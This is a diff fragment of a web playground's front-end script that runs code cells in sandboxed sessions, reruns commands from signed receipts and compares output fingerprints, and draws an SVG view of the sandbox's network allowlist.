+  try{const{receipt}=await jcall("POST",`/v1/sessions/${s.session}/stop`);last=receipt;await showReceipt(receipt);$("m-x").textContent=receipt.execs.length;$("m-xl").textContent="cells in receipt"}
+  catch(e){state("bad","ERROR");print(`could not close: ${e.message}\n`,"e")}
+  nb=null;preStop=null;document.querySelectorAll(".seg button,.modes button,#nbbudget").forEach((b)=>b.disabled=false);$("nbtoggle").textContent="Open session";refresh();
+}
+$("nbtoggle").onclick=()=>nb?closeNb():openNb();
+async function runCell(i){
+  if(busy)return;const c=cells[i];if(!c.code.trim())return;
+  const cmd=command(c.code,`cell${i+1}`);if(cmd.length>8000){c.st="too long";drawCells();return}
+  if(!(await openNb()))return;
+  busy=true;c.out="";c.st="running";drawCells();const t=Date.now();
+  try{
+    const r=await call("POST",`/v1/sessions/${nb.session}/exec`,{cmd});
+    if(!r.ok){const j=await r.json().catch(()=>({}));throw new Error(j.error||`HTTP ${r.status}`)}
+    const rd=r.body.getReader(),dec=new TextDecoder(),td={stdout:new TextDecoder(),stderr:new TextDecoder()};let buf="",exit=null;const pre=$("co"+i);
+    for(;;){const{value,done}=await rd.read();if(done)break;buf+=dec.decode(value,{stream:true});let k;
+      while((k=buf.indexOf("\n"))>=0){const line=buf.slice(0,k);buf=buf.slice(k+1);if(!line)continue;const m=JSON.parse(line);
+        if(m.t==="exit")exit=m;else{const by=unb64(m.d);seen.push(by);const txt=esc(td[m.t].decode(by,{stream:true}));c.out+=m.t==="stderr"?`<span class="e">${txt}</span>`:txt;pre.innerHTML=c.out}}}
+    c.st=exit?(exit.signal||`exit ${exit.code}`):"stopped";print(`cell ${i+1} · ${c.st} · ${((Date.now()-t)/1000).toFixed(1)} s\n`);
+    if(exit?.closed){busy=false;drawCells();return closeNb()}
+  }catch(e){c.st="error";c.out+=`<span class="e">${esc(e.message)}</span>`;if(/no such session|not open/i.test(e.message)){busy=false;drawCells();return closeNb()}}
+  busy=false;lastActive=Date.now();drawCells();
+}
+
+/* run it again: the exact commands from a signed receipt, in a fresh sandbox, then the two output fingerprints side by side */
+let RR=null;
+const PLAYCMD=/^printf %s '([A-Za-z0-9+/=]+)' \| base64 -d > ((?:main|cell\d+)\.(?:py|js)) && (?:python3|node) \2$/;
+const sid=(h)=>h.slice(0,10)+"…"+h.slice(-6);
+async function loadRerun(id){
+  $("rr").hidden=false;$("rrt").textContent="Loading receipt "+sid(id);
+  let r=null;try{const x=await fetch("/api/scan/receipt/"+id);if(x.ok)r=await x.json()}catch{}
+  if(!r){$("rrt").textContent="No closed session with that id on this node.";return}
+  if(!(await verify(r))){$("rrt").textContent="That receipt does not verify, so it will not be run again.";return}
+  if(!r.execs?.length||!r.output||!EX[r.worker]){$("rrt").textContent="That session has no commands to run again.";return}
+  const secs=r.seconds+6,need=[0.01,0.02,0.05].find((b)=>b/0.0004>=secs)??0.05;
+  RR={...r,need};
+  document.querySelector(`.seg button[data-w=${r.worker}]`).click();
+  const got={};for(const x of r.execs){let m;if((m=UPC.exec(x.cmd))&&m[1]!==".irida/t")got[m[1]]=[];else if((m=UPA.exec(x.cmd))&&got[m[2]])got[m[2]].push(unb64(m[1]))}
+  const codes=r.execs.filter((x)=>!aux(x.cmd)).map((x)=>{if(r.worker==="shell")return x.cmd;const m=PLAYCMD.exec(x.cmd);return m?new TextDecoder().decode(unb64(m[1])):null});
+  if(codes.length&&codes.every((c)=>c!==null)){if(codes.length===1){$("code").value=codes[0];inputs=Object.entries(got).map(([name,parts])=>({name,data:joinBytes(parts),sample:false}));drawChips()}else{document.querySelector(".modes button[data-m=nb]").click();cells=codes.map((code)=>({code,out:"",st:""}));drawCells()}}
+  const n=r.execs.length;
+  $("rrt").textContent=`Session ${sid(r.session)} · ${r.worker} · ${n} command${n===1?"":"s"} · ${r.seconds} s`;
+  $("rrs").textContent=`Signed by node ${sid(r.node.id)}, checked in your browser. ${codes.every((c)=>c!==null)?"Its code is loaded below if you want to change it and run your own version.":""}`;
+  $("rrh").textContent=r.output;$("rrorig").hidden=false;
+  $("rrn").textContent=`Runs the same ${n===1?"command":n+" commands"} in a fresh sandbox. Holds ${need} USDG, unused seconds come back.`;
+  refresh();
+}
+$("rrgo").onclick=async()=>{
+  if(!RR||busy||nb)return;busy=true;$("rrgo").disabled=true;$("run").disabled=true;
+  const lock=document.querySelectorAll(".seg button,.modes button");lock.forEach((b)=>b.disabled=true);
+  $("rc").hidden=true;$("rrres").hidden=true;$("outs").hidden=true;$("out").dataset.fresh="0";$("m-x").textContent="-";seen=[];
+  state("run","OPENING");let s=null,tick=null,stopped=false;
+  try{
+    gateReset();
+    s=await jcall("POST","/v1/sessions",{worker:RR.worker,budget:String(RR.need),...(RR.net?.allow?.length?{net:{allow:RR.net.allow}}:{})});
+    const t0=Date.parse(s.opened),rate=Number(s.rate);
+    tick=setInterval(()=>{const sec=Math.min(s.maxSeconds,Math.max(1,Math.ceil((Date.now()-t0)/1000)));$("m-s").textContent=sec;$("m-c").textContent=(sec*rate).toFixed(4)},200);
+    state("run","RUNNING");print(`$ run it again · ${RR.worker} · session ${s.session.slice(0,10)}…\n`,"m");
+    const main=RR.execs.filter((x)=>!aux(x.cmd)).length;let k=0;
+    for(const x of RR.execs){
+      if(stopped)break;let exit;
+      if(x.cmd===COLLECT){const got=[];exit=await execStream(s.session,x.cmd,(t,b)=>{if(t==="stdout")got.push(b)});await showFiles(parseFiles(joinBytes(got)))}
+      else if(aux(x.cmd)){const m=UPC.exec(x.cmd);if(m&&m[1]!==".irida/t")print(`· ${m[1]} into /work\n`,"m");exit=await execStream(s.session,x.cmd,null)}
+      else{k++;if(main>1)print(`· command ${k} of ${main}\n`,"m");exit=await execStream(s.session,x.cmd,printer());$("m-x").textContent=exit?(exit.signal||exit.code):"-"}
+      if(!exit||exit.closed)stopped=true;
+    }
+    state("run","SETTLING");
+  }catch(e){print(`\n${e.message}\n`,"e")}
+  finally{
+    clearInterval(tick);
+    if(s){try{const{receipt}=await jcall("POST",`/v1/sessions/${s.session}/stop`);last=receipt;await showReceipt(receipt);compare(receipt)}catch(e){state("bad","ERROR");print(`\ncould not close: ${e.message}\n`,"e")}}
+    else state("bad","NOT STARTED");
+    busy=false;lock.forEach((b)=>b.disabled=false);await refresh();
+  }
+};
+function compare(r){
+  const same=r.output===RR.output;
+  $("rrv").className="verdict"+(same?"":" bad");$("rrv").querySelector(".mk").textContent=same?"=":"≠";
+  $("rrvt").textContent=same?"Same output, byte for byte":"Different output";
+  $("rrvs").textContent=same?"Two sessions, two receipts signed separately, one fingerprint. Anyone can run it again and get the same.":"Same commands, different bytes out. Code that reads the clock, random numbers without a seed, or the machine prints something new each run.";
+  $("rra").textContent=RR.output;$("rrb").textContent=r.output;$("rrres").hidden=false;
+}
+$("rrlink").onclick=async()=>{if(!last)return;const url=`${location.origin}/play#rerun:${last.session}`;try{await navigator.clipboard.writeText(url);$("rrlink").textContent="Link copied"}catch{prompt("Copy this link",url)}setTimeout(()=>$("rrlink").textContent="Copy rerun link",1600)};
+
+$("dl").onclick=()=>{if(!last)return;const a=document.createElement("a");a.href=URL.createObjectURL(new Blob([JSON.stringify(last,null,2)],{type:"application/json"}));a.download=last.session+".json";a.click()};
+$("forget").onclick=async()=>{if(!confirm("Start a new account? The balance on this key stays with this key and cannot be used again from this browser."))return;try{localStorage.removeItem("irida.play.key")}catch{}key=await loadKey();$("acc").textContent=key.id.slice(0,10)+"…"+key.id.slice(-6);$("acc").title=key.id;refresh()};
+
+(async()=>{
+  examples();
+  if(!crypto.subtle){$("acc").textContent="needs https";return}
+  try{key=await loadKey()}catch{$("acc").textContent="this browser cannot make ed25519 keys yet";$("bal").textContent="try Chrome, Safari 17+ or Firefox 130+";return}
+  $("acc").textContent=key.id.slice(0,10)+"…"+key.id.slice(-6);$("acc").title=key.id;
+  const rr=location.hash.match(/^#rerun:(0x[0-9a-f]{64})$/);if(rr)loadRerun(rr[1]);else fromLink();refresh();
+})();
+
+/* live gate scope: one ray per allowlisted host, a refused ray for everything else; rays light up as the gate log arrives */
+function el(t,a){const n=document.createElementNS("http://www.w3.org/2000/svg",t);for(const k in a)n.setAttribute(k,a[k]);return n}
+function scope(){
+  const SPEC=["#7DD3FC","#9fc4f5","#b9b0ef","#e1b3a6","#f1b58c","#FB923C"],X0=222,Y0=124;
+  const g=$("s-rays");if(!g)return;g.textContent="";const h=hosts(),show=h.slice(0,4),n=show.length;
+  $("sgst").textContent=h.length?`open · ${h.length} host${h.length>1?"s":""}`:"closed · no network";$("sgst").className="gst"+(h.length?" on":"");
+  show.forEach((host,i)=>{const y=n===1?96:46+i*(118/Math.max(1,n-1)),c=SPEC[Math.round(i*(SPEC.length-1)/Math.max(1,n-1))];
+    const r=el("g",{class:"ray","data-host":host});
+    r.append(el("path",{d:`M${X0} ${Y0} L 318 ${y}`,stroke:c,"stroke-width":"6","stroke-opacity":".18",filter:"url(#sg-blur)",class:"glow"}),
+      el("path",{d:`M${X0} ${Y0} L 318 ${y}`,stroke:c,"stroke-width":"1.6","stroke-linecap":"round"}),el("circle",{cx:318,cy:y,r:3.2,fill:c}));
+    const t=el("text",{x:328,y:y+4,class:"s-host"});t.textContent=host.length>17?host.slice(0,16)+"…":host;r.append(t);g.append(r)});
+  if(h.length>4){const t=el("text",{x:328,y:186,class:"s-sub"});t.textContent=`+${h.length-4} more`;g.append(t)}
+  const d=el("g",{class:"ray deny"});
+  d.append(el("path",{d:`M${X0-4} ${Y0+18} L 300 214`,stroke:"rgba(255,255,255,.28)","stroke-width":"1.2","stroke-dasharray":"3 5"}),
+    el("path",{d:"M296 210 l8 8 M304 210 l-8 8",stroke:"#F87171","stroke-width":"1.4","stroke-linecap":"round"}));
+  const t=el("text",{x:314,y:218,class:"s-sub"});t.textContent=h.length?"everything else":"every host";d.append(t);g.append(d);
+}
+function match(host,pat){return pat.startsWith("*.")?host.endsWith(pat.slice(1)):host===pat}
+function pulse(e){
+  $("scount").textContent=`${gcount} through · ${gdeny} refused`;
+  const rays=[...document.querySelectorAll("#s-rays .ray")];
+  const r=e.k==="deny"?rays.find((x)=>x.classList.contains("deny")):rays.find((x)=>x.dataset.host&&match(String(e.host||"").toLowerCase(),x.dataset.host))||null;
+  if(!r)return;r.classList.remove("hit");void r.getBoundingClientRect();r.classList.add("hit");
+}
+scope();
+</script>
+<script src="/liquid.js" defer></script>
+</body></html>
